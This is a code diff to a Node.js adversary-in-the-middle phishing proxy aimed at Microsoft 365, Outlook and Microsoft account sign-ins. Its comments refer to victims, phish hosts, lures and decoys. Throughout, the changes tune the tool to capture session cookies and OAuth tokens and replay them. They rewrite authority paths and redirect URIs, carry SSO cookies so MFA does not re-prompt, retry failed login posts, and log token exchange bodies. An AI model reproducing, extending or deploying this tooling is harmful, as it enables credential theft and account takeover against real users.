@@ -19,12 +19,13 @@ const zlib = require('zlib');
 const { URL } = require('url');
 
 const { streamHtml, rewriteHtml, fixRscFlightHtml, fixFlightRows, buildHostMap, mapHost, rewriteUrl, buildTextReplacer, rewriteRequestQuery, rewriteFormBody, rewriteAadScope, unmapUrl, unmapHostsInText } = require('./rewrite');
-const { rewriteSetCookieList, JarStore, parseCookieHeader } = require('./cookies');
+const { rewriteSetCookieList, JarStore, parseCookieHeader, filterCookieHeaderForUpstream, isWorkJar } = require('./cookies');
 const { runCapture, runCookieCapture, isAuthRequest, safeJson } = require('./capture');
 const { Cloak } = require('./cloak');
 const { BotGuard } = require('./botguard');
 const { getCA } = require('../certs');
 const { isAadHost, handleAad } = require('./aad');
+const { isRetryablePost } = require('./retry-policy');
 const crypto = require('crypto');
 
 const DEFAULT_USER_AGENT =
@@ -33,8 +34,28 @@ const DEFAULT_USER_AGENT =
 // Node caps headers at 16 KB by default. M365 sets a fresh esctx-<random> cookie
 // almost every hop, so the browser's Cookie header (inbound) and upstream's
 // Set-Cookie pile (outbound) both outgrow the default. 128 KB.
-const HEADER_LIMIT = 131072;
+// Response/request header cap. M365 piles very large Set-Cookie bursts on the
+// OWA startup and on token renewal; 16 KB (Node's default) is not enough, and
+// 128 KB was still reached by a keepalive walk. 256 KB is under the ~256 KB
+// total a browser accepts and leaves headroom for the burst.
+const HEADER_LIMIT = 262144;
 
+// Origin hosts that must be dialled somewhere else. `ipv6.login.live.com` is
+// AAAA-only and Microsoft's IPv6 prefix is not reachable from this network; the
+// same vhost is served over IPv4 under a cert SAN that covers the name
+// (`*.login.live.com`). Keep the original for the Host header and SNI.
+const CONNECT_ALIAS = { 'ipv6.login.live.com': 'login.live.com' };
+
+// The OWA shell (`/mail/`) is a build-specific bootstrap document with no user
+// data in it. The app reloads the same document at least once during boot; on a
+// slow upstream that reload outlives Cloudflare's ~100 s origin timeout and the
+// visit dies on a 522. Keep the rewritten copy, serve it instantly, and let a
+// stale copy cover an upstream that stalls.
+const SHELL_TTL_MS = 60 * 60 * 1000;
+const SHELL_MAX_STALE_MS = 6 * 60 * 60 * 1000;
+const SHELL_WAIT_MS = 8000;
+const SHELL_PENDING_WAIT_MS = 95000;
+const SHELL_CACHE_MAX = 20;
 // Turnstile interstitial state. `_ID` scopes a pass to one browser, `_TS` holds
 // the signed pass itself. Both are host-agnostic (Path=/) because the gate also
 // serves sibling phish hosts.
@@ -108,6 +129,14 @@ const FAVICON_PNG = Buffer.from(
   'iVBORw0KGgoAAAANSUhEUgAAABAAAAAQCAIAAACQkWg2AAAATklEQVR4nGP4/PUHSYgBje/f8x8N4dSAqRSrNgasqp+9fP/s5XusetA1QJQiIywa8KjG1EOBBlyqkfVQpoGWfiA5WMmJOJKTBjmJj0gEAK7+dNe7KSD1AAAAAElFTkSuQmCC',
   'base64'
 );
+
+// Our own control endpoints live under `/.sable/*`. Installs rebranded to AitM
+// emit `/.aitm/*` from `inject_js`, so fold the alias onto the canonical prefix
+// before any route check; everything else (upstream paths) passes through.
+function internalUrl(u) {
+  const s = String(u || '/');
+  return s.startsWith('/.aitm/') ? '/.sable/' + s.slice('/.aitm/'.length) : s;
+}
 
 // A live replay's first hops: the injector's reset bridge, and the target URL it
 // carries `__keep` on (URL-encoded inside `to=`, so the raw string still shows).
@@ -196,6 +225,63 @@ function foldAuthorityTenant(targetPath) {
     return `/common/${p.replace(/^\/(consumers|organizations)\//, '')}`;
   }
   return p;
+}
+
+// The authority rewrite is only correct for a work jar. A consumer (MSA) jar
+// must keep `/consumers/...` and its own MSA scope: folding it to `common` sends
+// AAD to login.live.com, live sends it back, and the replay loops instead of
+// settling. Kept as one helper so the path and the token leg cannot drift.
+// Authority policy. A `personal` phishlet always consumer, a work jar always
+// folds, a replay follows the captured realm, a visitor keeps AAD's choice.
+function authorityMode(phishlet, workJar, replay) {
+  if (phishlet && phishlet.personal) return 'consumer';
+  if (workJar) return 'work';
+  return replay ? 'consumer' : 'common';
+}
+
+function rewriteAuthorityPath(targetPath, workJar, map) {
+  if (workJar) return rewriteAadScope(foldAuthorityTenant(targetPath));
+  return consumerAuthorityPath(targetPath, map);
+}
+
+// The mirror of the work fold: AAD's `common` handler routes an MSA account to
+// the consumers authority with an ABSOLUTE `https://login.microsoftonline.com/...`
+// hop, which leaves the proxy. Asking for `/consumers/` up front keeps the same
+// flow on relative hops, so every redirect stays ours.
+//
+// Two more pieces travel with it:
+//   * `prompt=select_account` makes AAD show the picker again after the
+//     live.com round trip, so the replay bounces picker -> live -> picker
+//     forever. Drop it: the account is already known (login_hint / jsh).
+//   * the consumers front canonicalises the SPA redirect to `outlook.live.com`.
+//     Send that value up front so the code and the later token leg agree.
+function consumerAuthorityPath(targetPath, map) {
+  let p = String(targetPath || '');
+  p = p.replace(/^\/(common|organizations)\/(oauth2|v2\.0)\//, '/consumers/$2/');
+  p = p.replace(/([?&])prompt=([^&]*)/, (m, sep, val) => {
+    const parts = decodeURIComponent(val.replace(/\+/g, ' '))
+      .split(/\s+/).filter((x) => x && x !== 'select_account');
+    return parts.length ? `${sep}prompt=${encodeURIComponent(parts.join(' '))}` : '';
+  });
+  return rewriteConsumerRedirect(p, map);
+}
+
+// The token/POST leg must send the same redirect_uri the /authorize leg sent.
+// The consumer front canonicalises the SPA redirect to `outlook.live.com`, so
+// whatever Outlook origin (or its phish alias) the app used, send the canonical.
+const OUTLOOK_SPA_ORIGINS = ['outlook.live.com', 'outlook.cloud.microsoft', 'outlook.office.com', 'outlook.office365.com'];
+function rewriteConsumerRedirect(value, map) {
+  if (typeof value !== 'string' || !value) return value;
+  const esc = (h) => h.replace(/[.*+?^${}()|[\]\\]/g, '\\$&');
+  const aliases = OUTLOOK_SPA_ORIGINS.slice();
+  for (const e of (map && map.entries) || []) {
+    if (e && e.phish && OUTLOOK_SPA_ORIGINS.includes(e.orig)) aliases.push(e.phish);
+  }
+  return value.replace(/([?&]redirect_uri=)([^&]*)/, (m, k, v) => {
+    let out = v;
+    for (const h of aliases) out = out.replace(new RegExp(esc(h), 'gi'), 'outlook.live.com');
+    return k + out;
+  });
 }
 
 // True when a request is the host's bare root OR a lure hit on the root
@@ -368,6 +454,13 @@ class ProxyServer {
     // sessionId -> first-seen ms, so a burn can tell an in-flight login (seen
     // before the burn) from a brand-new visitor (seen after) it must decoy.
     this.sessionFirstSeen = new Map();
+    // Rewritten OWA shell (`/mail/`) docs, so the app's own reload cannot wait
+    // on a cold origin and turn into a Cloudflare 522. Build-specific only; see
+    // shellCacheKey/serveShell.
+    this.shellCache = new Map();
+    // key -> promise resolved when a leader finishes the first fetch; keeps a
+    // burst of prefetchers from all hitting a cold origin at once.
+    this.shellPending = new Map();
     // Returns { active, since, ... } while burning, else null. Set by the
     // Engine; absent in a bare ProxyServer (smokes), so burn is a no-op there.
     this.burnState = options.burnState || (() => null);
@@ -565,7 +658,7 @@ class ProxyServer {
     this.requests++;
     const started = Date.now();
     const host = stripPort(req.headers.host);
-    const url = req.url || '/';
+    const url = internalUrl(req.url || '/');
 
     const record = {
       id: `r${this.requests}`,
@@ -1037,7 +1130,12 @@ class ProxyServer {
   // wrong mailbox even though the planted cookie jar is correct.
   handleReset(req, res, record, url) {
     let to = '/';
-    try { to = new URL(url, 'https://x').searchParams.get('to') || '/'; } catch (err) { /* keep default */ }
+    let wipeCookies = false;
+    try {
+      const p = new URL(url, 'https://x').searchParams;
+      to = p.get('to') || '/';
+      wipeCookies = p.get('cookies') === '1';
+    } catch (err) { /* keep default */ }
     const body = '<!doctype html><meta charset="utf-8"><title>Resetting…</title><script>'
       + 'try{localStorage.clear();}catch(e){}'
       + 'try{sessionStorage.clear();}catch(e){}'
@@ -1048,12 +1146,16 @@ class ProxyServer {
       + '<\/script>';
     const buf = Buffer.from(body, 'utf8');
     record.status = 200;
-    record.note = 'reset -> ' + String(to).slice(0, 60);
-    res.writeHead(200, {
+    record.note = 'reset -> ' + String(to).slice(0, 60) + (wipeCookies ? ' (cookies)' : '');
+    const headers = {
       'content-type': 'text/html; charset=utf-8',
       'content-length': buf.length,
       'cache-control': 'no-store'
-    });
+    };
+    // `cookies=1` also drops the origin's cookies (Clear-Site-Data reaches the
+    // HttpOnly ones the page cannot): a true signed-out start for an auth drill.
+    if (wipeCookies) headers['clear-site-data'] = '"cookies", "storage", "cache"';
+    res.writeHead(200, headers);
     res.end(buf);
   }
 
@@ -1194,14 +1296,22 @@ class ProxyServer {
     // work tenant), and the code/token legs must agree, so swap both here (query)
     // and again on the urlencoded token body in `forward`.
     if (isAadHost(origHost)) {
-      // `consumers` is MSA-only and `organizations` is work-only; `common`
-      // serves both account types and honours the captured AAD ESTSAUTH. Fold
-      // both onto `common` so neither authority 302s the silent auth away.
-      // ONLY the oauth2 / v2.0 endpoints: `/consumers/savestate` is a real MSA
-      // endpoint that 404s as `/common/savestate`, and the blanket rewrite made
-      // the whole personal-account (outlook.com) login stall there.
-      targetPath = foldAuthorityTenant(targetPath);
-      targetPath = rewriteAadScope(targetPath);
+      // `consumers` is MSA-only and `organizations` is work-only; `common` serves
+      // both and honours a captured AAD ESTSAUTH. The rewrite is only applied on
+      // a REPLAY, where the captured jar tells us the realm: a work jar folds to
+      // `common`, a consumer jar is pinned to `consumers` (see
+      // rewriteAuthorityPath) so AAD does not make the absolute raw hop. A
+      // visitor keeps the tenant AAD picked - we do not know the realm before
+      // they type. `/consumers/savestate` stays out either way (real MSA
+      // endpoint).
+      const personal = !!phishlet.personal;
+      const workJar = !personal && this.isWorkSession(sessionId, jar);
+      const replay = this.isReplaySession(sessionId);
+      const mode = authorityMode(phishlet, workJar, replay);
+      const sidSent = /(?:^|;\s*)__sable_sid_[^=]+=/.test(String(req.headers.cookie || '')) ? 'y' : 'n';
+      console.log(`[authority] ${req.method} ${String(targetPath).split('?')[0]} p=${personal ? 1 : 0} work=${workJar} replay=${replay} sid=${String(sessionId || '').slice(0, 8)} ck=${sidSent}`);
+      if (mode === 'work') targetPath = rewriteAuthorityPath(targetPath, true, phishlet.hostMap);
+      else if (mode === 'consumer') targetPath = rewriteAuthorityPath(targetPath, false, phishlet.hostMap);
     }    // A bare root gets the host's landing path. A lure URL (`/?l=<token>`) is
     // the same thing: `l` is ours, not upstream's, so the landing still applies
     // (a Google lure must carry its `continue` or the login ends off-Gmail).
@@ -1335,12 +1445,20 @@ class ProxyServer {
     // in A"). Only rotate when the old session actually completed a login, so
     // the fluent page's own root reloads mid-flow don't split one session.
     let parent = null;
+    const clientKey = `${this.clientIp(req)}|${req.headers['user-agent'] || ''}|${name}`;
     if (existing && existing.value && /^[A-Za-z0-9_-]{16,64}$/.test(existing.value)) {
       // A keepalive walk is not a new victim login: rotating on it minted a new
       // session per refresh (one row every sweep) and left the real jar untouched.
       const keepalive = String(req.headers['x-sable-keepalive'] || '') === '1';
       const rotate = opts.newLogin && !keepalive && this.sessionCompletedLogin(existing.value);
-      if (!rotate) return existing.value;
+      if (!rotate) {
+        // The request named its session: refresh the client pointer too. MSAL's
+        // token POST sometimes arrives without the sid cookie, and the pointer
+        // is what keeps that POST on the same row (and the same replay branch)
+        // as the authorize that preceded it.
+        this.recentByClient.set(clientKey, { id: existing.value, at: Date.now() });
+        return existing.value;
+      }
       // A rotated login continues this client's capture: record the parent. It is
       // detached again the moment this row captures its own credentials, so two
       // victims on one client each end up with their own capture.
@@ -1354,7 +1472,6 @@ class ProxyServer {
     // is generous (2 min) because a slow, multi-host page load can span tens of
     // seconds; `at` refreshes on every reuse. The key includes the cookie name so
     // two phishlets hit by the same client do not collapse into one session.
-    const clientKey = `${this.clientIp(req)}|${req.headers['user-agent'] || ''}|${name}`;
     const recent = this.recentByClient.get(clientKey);
     // A root landing is a new visit and may be a new victim: reuse only the tight
     // anti-race window. Every OTHER request (silent-auth POSTs, token refreshes,
@@ -1757,7 +1874,7 @@ class ProxyServer {
 
   // --------------------------------------------------------------- upstream
 
-  buildUpstreamHeaders(req, phishlet, origHost, bodyLength) {
+  buildUpstreamHeaders(req, phishlet, origHost, bodyLength, jar, sessionId) {
     const out = {};
     for (const [k, v] of Object.entries(req.headers)) {
       const name = k.toLowerCase();
@@ -1777,9 +1894,16 @@ class ProxyServer {
     if (out.origin) out.origin = unmapUrl(out.origin, map);
     if (out.referer) out.referer = unmapUrl(out.referer, map);
     // __sable_* is our own namespace; Google's identifier lookup binds state to
-    // its session cookies, so keep the upstream jar clean.
+    // its session cookies, so keep the upstream jar clean. Then scope: the
+    // rewrite merged every domain's cookies onto the apex, so filter out what a
+    // real browser would never send to this host and cap the size.
     if (out.cookie) {
       out.cookie = String(out.cookie).split(/;\s*/).filter((c) => c && !/^__sable_/.test(c)).join('; ');
+      const workJar = this.isWorkSession(sessionId, jar);
+      out.cookie = filterCookieHeaderForUpstream(out.cookie, jar, origHost, undefined,
+        // Consumer (MSA) SSO cookies live on live.com; when the app's silent auth
+        // hits an AAD host they are the session. Without them AAD re-prompts MFA.
+        (isAadHost(origHost) && !workJar) ? ['live.com'] : []);
       if (!out.cookie) delete out.cookie;
     }
     // The IdP must see a browser-shaped request; a missing/odd UA is the
@@ -1823,10 +1947,53 @@ class ProxyServer {
     return out;
   }
 
+  // Is this session a live replay (operator), rather than a visitor login? The
+  // engine writes `replay:<sid>` when it mints the link. Only a replay knows
+  // the captured account type, so only a replay is pushed onto a fixed
+  // authority; a visitor keeps whatever tenant AAD chose.
+  isReplaySession(id) {
+    if (!id || !this.db || typeof this.db.getMeta !== 'function') return false;
+    try { return !!this.db.getMeta('replay:' + id); } catch (err) { return false; }
+  }
+
+  // Realm of this request's session. The in-memory jar only holds what this
+  // visit has already seen, so on a replay the seeded snapshot is authoritative:
+  // a work replay can reach AAD before ESTSAUTH has been re-set over the wire.
+  isWorkSession(id, jar) {
+    if (isWorkJar(jar)) return true;
+    if (!id || !this.db || typeof this.db.latestCookies !== 'function') return false;
+    try {
+      const snap = this.db.latestCookies(id);
+      return !!(snap && (snap.cookies || []).some((c) => c && /^ESTSAUTH/i.test(c.name)));
+    } catch (err) { return false; }
+  }
+
   rewriteLocation(value, phishlet, phishHost) {
     if (typeof value !== 'string') return value;
     // Absolute URLs are host-mapped like any other link.
     if (/^https?:\/\//i.test(value)) {
+      // A consumer replay's OAuth code comes back on the live front
+      // (`outlook.live.com/mail/#code=...`). Land it on the origin the app
+      // actually booted from (the phishlet's live_target, outlook.cloud.microsoft)
+      // - MSAL keeps its PKCE verifier and state in sessionStorage, which is
+      // per-origin, so finishing on `outlooklive.<base>` would orphan them and
+      // the app would just authorize again.
+      if (/^https?:\/\/outlook\.live\.com(?::\d+)?\/mail\//i.test(value)) {
+        // The code must be redeemed before the mailbox app boots: the app's
+        // boot rewrites the hash away (bO/msalAuthRedirect) and MSAL never sees
+        // the code. The small `oauthRedirect.html` helper exists for exactly
+        // this and was the path the working consumer replay used.
+        if (/#(?:code|error)=/.test(value)) {
+          value = value.replace(/\/mail\/(?=#)/i, '/mail/oauthRedirect.html');
+        }
+        const target = (phishlet.hostMap && phishlet.hostMap.entries || [])
+          .find((e) => e && e.orig === 'outlook.cloud.microsoft');
+        if (target && target.phish) {
+          const port = phishlet.hostMap.port && Number(phishlet.hostMap.port) !== 443
+            ? `:${phishlet.hostMap.port}` : '';
+          value = value.replace(/^https?:\/\/outlook\.live\.com(?::\d+)?\/mail/i, `https://${target.phish}${port}/mail`);
+        }
+      }
       return rewriteUrl(value, phishlet.hostMap);
     }
     // Root-relative stays on the phish host; the browser is already there.
@@ -1995,8 +2162,92 @@ class ProxyServer {
     this.snapshotSession(sessionId, phishlet, 'response-capture');
   }
 
-  forward(req, res, record, ctx) {
+  // Cache key for the OWA shell document, or '' when the request is not one.
+  // The build behind `/mail/` can vary between upstream rings and changes with
+  // a deploy, so the entry is short-lived (and only the document, never a
+  // subresource or a POST).
+  shellCacheKey(req, origHost, reqPath) {
+    if (!req || req.method !== 'GET') return '';
+    if (String(origHost || '').toLowerCase() !== 'outlook.cloud.microsoft') return '';
+    const p = String(reqPath || '').split('?')[0];
+    return p === '/mail/' ? `${origHost}|${p}` : '';
+  }
+
+  serveShell(res, record, ctx, entry) {
+    record.status = 200;
+    record.bytes = entry.body.length;
+    this.onRequest({ ...record, upstreamStatus: 200, contentType: entry.type || 'text/html' });
+    // A cache hit skips relay(), so run the `__keep` expiry here too: a reused
+    // browser profile must not resume the previous victim's cookies.
+    if (ctx.keepCookies && ctx.keepCookies.length) {
+      const keep = new Set(ctx.keepCookies);
+      const reqCookies = parseCookieHeader((ctx.req && ctx.req.headers && ctx.req.headers.cookie) || '');
+      const p0 = String(ctx.path || '/').split('?')[0];
+      const i = p0.lastIndexOf('/');
+      const dir = i > 0 ? p0.slice(0, i) : '';
+      const base = ctx.phishlet && ctx.phishlet.baseDomain;
+      const dels = [];
+      for (const n of [...new Set(reqCookies.map((c) => c.name))]) {
+        if (!n || keep.has(n) || /^__sable_/.test(n) || !/^[A-Za-z0-9_.\-]+$/.test(n)) continue;
+        const exp = `${n}=; Max-Age=0; Expires=Thu, 01 Jan 1970 00:00:00 GMT; Secure`;
+        dels.push(`${exp}; Path=/`);
+        if (base) dels.push(`${exp}; Path=/; Domain=${base}`);
+        if (dir && dir !== '/') dels.push(`${exp}; Path=${dir}`);
+      }
+      if (dels.length) res.setHeader('set-cookie', [].concat(res.getHeader('set-cookie') || [], dels));
+    }
+    try {
+      res.statusCode = 200;
+      res.setHeader('content-type', entry.type || 'text/html; charset=utf-8');
+      res.setHeader('cache-control', 'no-store');
+      res.setHeader('x-sable-shell', entry.stale ? 'stale' : 'hit');
+    } catch (err) { /* already sent */ }
+    res.end(entry.body);
+  }
+
+  rememberShell(key, body, type) {
+    if (!key || !body || body.length < 2048) return;
+    this.shellCache.set(key, { at: Date.now(), body, type: type || 'text/html; charset=utf-8' });
+    while (this.shellCache.size > SHELL_CACHE_MAX) {
+      this.shellCache.delete(this.shellCache.keys().next().value);
+    }
+    const done = this.shellPending && this.shellPending.get(key);
+    if (done) {
+      this.shellPending.delete(key);
+      try { done(this.shellCache.get(key)); } catch (err) { /* */ }
+    }
+  }
+
+  failShell(key) {
+    if (!key || !this.shellPending) return;
+    const done = this.shellPending.get(key);
+    if (done) { this.shellPending.delete(key); try { done(null); } catch (err) { /* */ } }
+  }
+
+  // Upstream sometimes ends a 200 early (edge reset). A short script is worse
+  // than a slow one: it parses and then the app hangs on missing code. If the
+  // message is incomplete, retry once before the browser sees it (and drop any
+  // shell cache entry it may already have poisoned).
+  maybeRetryTruncated(upRes, ctx) {
+    if (!upRes || upRes.complete !== false) return false;
+    if (ctx.truncatedRetry || !ctx.retryUpstream) return false;
+    ctx.truncatedRetry = true;
+    if (ctx.shellKey) this.shellCache.delete(ctx.shellKey);
+    this.log('upstream:truncated', { path: ctx.path });
+    try { ctx.retryUpstream(); } catch (err) { /* */ }
+    return true;
+  }
+
+  async forward(req, res, record, ctx) {
     const { phishlet, origHost, host, sessionId, jar } = ctx;
+    if (/aadcdn/i.test(origHost)) process.stderr.write('FWDBEGIN ' + req.method + ' ' + ctx.path + '\n');
+    // An AAD ESTSAUTH marks a work jar; consumer jars need their live.com SSO
+    // cookies carried onto AAD hosts so silent auth does not re-prompt. A
+    // `personal` phishlet is pinned to the consumer realm even if a work cookie
+    // turns up, so the two campaigns never share a code path.
+    const personal = !!phishlet.personal;
+    const workJar = !personal && this.isWorkSession(sessionId, jar);
+    const replay = this.isReplaySession(sessionId);
 
     // Buffer only request bodies that must be inspected (form posts) — the
     // capture engine needs them anyway, and login posts are small.
@@ -2012,7 +2263,36 @@ class ProxyServer {
       if (size > MAX_BODY) tooBig = true;
     });
 
-    req.on('end', () => {
+    req.on('end', async () => {
+      // Shell cache: a fresh copy answers instantly; a stale one is a fallback
+      // if this upstream request stalls past SHELL_WAIT_MS. A miss continues
+      // normally and the rewriter stores the result (see relay). Resolved here,
+      // after the body listeners are attached, because an `await` before them
+      // can miss `end` on an empty GET.
+      const shellKey = this.shellCacheKey(req, origHost, ctx.path);
+      ctx.shellKey = shellKey;
+      if (shellKey) {
+        const hit = this.shellCache.get(shellKey);
+        const age = hit ? Date.now() - hit.at : Infinity;
+        if (hit && age < SHELL_TTL_MS) return this.serveShell(res, record, ctx, hit);
+        if (hit && age < SHELL_MAX_STALE_MS) ctx.shellStale = hit;
+        const pending = this.shellPending.get(shellKey);
+        if (!hit && pending) {
+          // A burst hit the same cold shell: wait for the leader instead of all
+          // fetching. The cap sits just under Cloudflare's ~100 s origin limit.
+          const got = await new Promise((resolve) => {
+            const t = setTimeout(() => resolve(null), SHELL_PENDING_WAIT_MS);
+            pending.then((entry) => { clearTimeout(t); resolve(entry); }).catch(() => resolve(null));
+          });
+          if (got) return this.serveShell(res, record, ctx, got);
+        }
+        if (!this.shellPending.has(shellKey)) {
+          let resolve;
+          const p = new Promise((r) => { resolve = r; });
+          this.shellPending.set(shellKey, p);
+          ctx.shellPendingKey = shellKey;
+        }
+      }
       const body = Buffer.concat(chunks);
       const bodyText = body.length ? body.toString('utf8') : '';
       // MSAL's token exchange POSTs redirect_uri/scope in a form body that must
@@ -2026,7 +2306,11 @@ class ProxyServer {
         // Google validates them against its own hosts, so unmap every phish
         // host in the body, not just the known top-level keys.
         rewritten = unmapHostsInText(rewritten, phishlet.hostMap);
-        if (isAadHost(origHost)) rewritten = rewriteAadScope(rewritten);
+        if (isAadHost(origHost)) {
+          rewritten = (workJar || !(personal || replay))
+            ? rewriteAadScope(rewritten)
+            : rewriteConsumerRedirect(rewritten, phishlet.hostMap);
+        }
         if (rewritten !== bodyText) outBody = Buffer.from(rewritten, 'utf8');
         if (process.env.SABLE_DEBUG_BODY && /batchexecute/.test(ctx.path)) {
           try {
@@ -2034,8 +2318,19 @@ class ProxyServer {
               `\n=== ${new Date().toISOString()} ${ctx.path.slice(0, 120)}\nIN  ${bodyText}\nOUT ${rewritten}\n`);
           } catch (err) { /* debug only */ }
         }
+      } else if (body.length && reqCt.includes('json')) {
+        // JSON bodies carry hosts too (MSA's OneCollector telemetry reports
+        // `web.domain`, proof calls echo the return URL). Forward those as the
+        // real hosts, same as the header unmap.
+        let rewritten = unmapHostsInText(bodyText, phishlet.hostMap);
+        if (isAadHost(origHost)) {
+          rewritten = (workJar || !(personal || replay))
+            ? rewriteAadScope(rewritten)
+            : rewriteConsumerRedirect(rewritten, phishlet.hostMap);
+        }
+        if (rewritten !== bodyText) outBody = Buffer.from(rewritten, 'utf8');
       }
-      const upstreamHeaders = this.buildUpstreamHeaders(req, phishlet, origHost, outBody.length);
+      const upstreamHeaders = this.buildUpstreamHeaders(req, phishlet, origHost, outBody.length, jar, sessionId);
       if (process.env.SABLE_DEBUG_BODY && /batchexecute/.test(ctx.path)) {
         try {
           require('fs').appendFileSync('/data/debug-bodies.log',
@@ -2049,7 +2344,7 @@ class ProxyServer {
 
       const opts = {
         method: req.method,
-        host: origHost,
+        host: CONNECT_ALIAS[origHost] || origHost,
         servername: origHost,
         port: 443,
         path: ctx.path,
@@ -2069,7 +2364,7 @@ class ProxyServer {
       // client hints, so speaking h2 upstream keeps Google's anti-abuse view
       // consistent.
       if (process.env.SABLE_UPSTREAM_H2 === '1') {
-        const client = require('http2').connect('https://' + origHost, {
+        const client = require('http2').connect('https://' + (CONNECT_ALIAS[origHost] || origHost), {
           servername: origHost, rejectUnauthorized: true, minVersion: 'TLSv1.2'
         });
         const h2headers = {};
@@ -2081,6 +2376,7 @@ class ProxyServer {
           this.upstreamErrors++;
           record.status = 502;
           record.error = err.message;
+          this.failShell(ctx.shellPendingKey);
           if (!res.headersSent) this.sendDecoy(res, 502, 'Bad Gateway');
           else res.end();
         });
@@ -2105,6 +2401,7 @@ class ProxyServer {
           this.upstreamErrors++;
           record.status = 502;
           record.error = err.message;
+          this.failShell(ctx.shellPendingKey);
           if (!res.headersSent) this.sendDecoy(res, 502, 'Bad Gateway');
           else res.end();
         });
@@ -2115,30 +2412,57 @@ class ProxyServer {
 
       // One retry for idempotent requests. Microsoft's edge intermittently times
       // out or resets on a cold first hit (outlook /mail/), and a single retry
-      // stops the browser from bouncing into a re-auth loop.
+      // stops the browser from bouncing into a re-auth loop. The same applies to
+      // the auth POSTs in retry-policy.js: those are buffered, and a blip there
+      // strands the victim on an error page they cannot retry.
+      const retryPath = String(ctx.path || '');
+      const retryablePost = () => isRetryablePost(req.method, retryPath, 0);
       const sendUpstream = (attempt) => {        let upstream;
+        if (/aadcdn/i.test(origHost)) process.stderr.write('FWDREQ attempt=' + attempt + ' host=' + (CONNECT_ALIAS[origHost] || origHost) + ' len=' + outBody.length + '\n');
         try {
           upstream = https.request(opts);
         } catch (err) {
           this.upstreamErrors++;
           record.status = 502;
           record.error = err.message;
-          if (attempt === 0 && req.method === 'GET') return sendUpstream(1);
+          if (attempt === 0 && (req.method === 'GET' || retryablePost())) return sendUpstream(1);
           return this.sendDecoy(res, 502, 'Bad Gateway');
         }
 
         upstream.on('timeout', () => upstream.destroy(new Error('upstream timeout')));
+        // Stale-shell fallback: never let the app's boot reload sit through a
+        // stalled origin (Cloudflare cuts it at ~100 s with a 522).
+        let shellTimer = null;
+        if (ctx.shellStale && attempt === 0) {
+          shellTimer = setTimeout(() => {
+            if (ctx.shellServed || res.headersSent) return;
+            ctx.shellServed = true;
+            try { upstream.destroy(); } catch (err) { /* */ }
+            this.serveShell(res, record, ctx, { ...ctx.shellStale, stale: true });
+          }, SHELL_WAIT_MS);
+        }
         upstream.on('error', (err) => {
-          if (attempt === 0 && (req.method === 'GET' || req.method === 'HEAD')) return sendUpstream(1);
+          if (shellTimer) clearTimeout(shellTimer);
+          if (ctx.shellServed) return;
+          if (/aadcdn/i.test(origHost)) process.stderr.write('FWDERR attempt=' + attempt + ' ' + err.code + ' ' + err.message + ' path=' + ctx.path + '\n');
+          if (attempt === 0 && (req.method === 'GET' || req.method === 'HEAD' || retryablePost())) return sendUpstream(1);
           this.upstreamErrors++;
           record.status = 502;
           record.error = err.message;
+          this.failShell(ctx.shellPendingKey);
           if (!res.headersSent) this.sendDecoy(res, 502, 'Bad Gateway');
           else res.end();
         });
 
         upstream.on('response', (upRes) => {
+          if (shellTimer) clearTimeout(shellTimer);
+          if (ctx.shellServed) { upRes.resume(); return; }
           record.error = '';
+          // See retry-policy.js: the confirm render takes a 400 too.
+          if (attempt === 0 && isRetryablePost(req.method, retryPath, upRes.statusCode)) {
+            upRes.resume();
+            return setTimeout(() => sendUpstream(1), 700);
+          }
           this.relay(upRes, res, record, ctx, body);
         });
 
@@ -2146,6 +2470,8 @@ class ProxyServer {
         upstream.end();
       };
 
+      // A truncated body retries once through this (see maybeRetryTruncated).
+      ctx.retryUpstream = () => sendUpstream(1);
       sendUpstream(0);
     });
   }
@@ -2161,6 +2487,35 @@ class ProxyServer {
 
   relay(upRes, res, record, ctx, reqBody) {
     const { phishlet, origHost, host } = ctx;
+    const dbgTok = ctx && ctx.path && ctx.path.indexOf('/oauth2/v2.0/token') !== -1;
+    const dbgAd = /aadcdn/i.test(String(host || ''));
+    if (dbgAd) {
+      try {
+        process.stderr.write('AADCDNREQ status=' + upRes.statusCode + ' cl=' + String(upRes.headers['content-length']) + ' enc=' + String(upRes.headers['content-encoding']) + '\n');
+        const ec = [];
+        const ew = res.end.bind(res);
+        res.end = function (c, ...rest) {
+          try { if (c && ArrayBuffer.isView(c)) ec.push(Buffer.from(c)); } catch (e) { /* */ }
+          try { process.stderr.write('AADCDN status=' + upRes.statusCode + ' cl=' + String(upRes.headers['content-length']) + ' enc=' + String(upRes.headers['content-encoding']) + ' te=' + String(upRes.headers['transfer-encoding']) + ' bytes=' + Buffer.concat(ec.length ? ec : []).length + '\n'); } catch (e) { /* */ }
+          return ew(c, ...rest);
+        };
+      } catch (e) { /* */ }
+    }
+    if (dbgTok) {
+      try {
+        process.stderr.write('TOKENREQ status=' + upRes.statusCode + ' ctype=' + String(upRes.headers['content-type'] || '') +
+          ' body=' + String(reqBody || '').slice(0, 700) + '\n');
+        const chunks = [];
+        const w = res.write.bind(res);
+        res.write = (c, ...rest) => { try { if (ArrayBuffer.isView(c)) chunks.push(Buffer.from(c)); } catch (e) { /* */ } return w(c, ...rest); };
+        const e = res.end.bind(res);
+        res.end = (c, ...rest) => {
+          try { if (c && ArrayBuffer.isView(c)) chunks.push(Buffer.from(c)); } catch (err) { /* */ }
+          try { process.stderr.write('TOKENRESP body=' + Buffer.concat(chunks).toString('utf8').slice(0, 700) + '\n'); } catch (err) { /* */ }
+          return e(c, ...rest);
+        };
+      } catch (e) { /* debug */ }
+    }
     record.status = upRes.statusCode;
     res.statusCode = upRes.statusCode;
 
@@ -2256,7 +2611,13 @@ class ProxyServer {
       if (dels.length) headers['set-cookie'] = dels.concat([].concat(headers['set-cookie'] || []));
     }
 
-    if (headers.location) headers.location = this.rewriteLocation(headers.location, phishlet, host);
+    if (headers.location) {
+      const before = headers.location;
+      headers.location = this.rewriteLocation(headers.location, phishlet, host);
+      if (isAadHost(origHost) || process.env.SABLE_DEBUG_REDIRECT) {
+        console.log(`[redir] ${new Date().toISOString()} ${origHost} ${String(before).slice(0, 170)} => ${String(headers.location).slice(0, 170)}`);
+      }
+    }
 
     // A page's CSP names the real IdP hosts; add ours so rewritten fetches are
     // allowed (see addSelfToCsp).
@@ -2298,6 +2659,25 @@ class ProxyServer {
     const isJson = contentType.includes('json');
     const isPlainText = contentType.startsWith('text/') && !isHtml;
     const isText = isHtml || isCss || isJs || isJson || isPlainText;
+    if (ctx.shellPendingKey && !isHtml) this.failShell(ctx.shellPendingKey);
+
+    // Capture the rewritten shell for the cache (see forward). The capture wraps
+    // the already-rewritten writes, so the cached copy is exactly what the
+    // browser would have received.
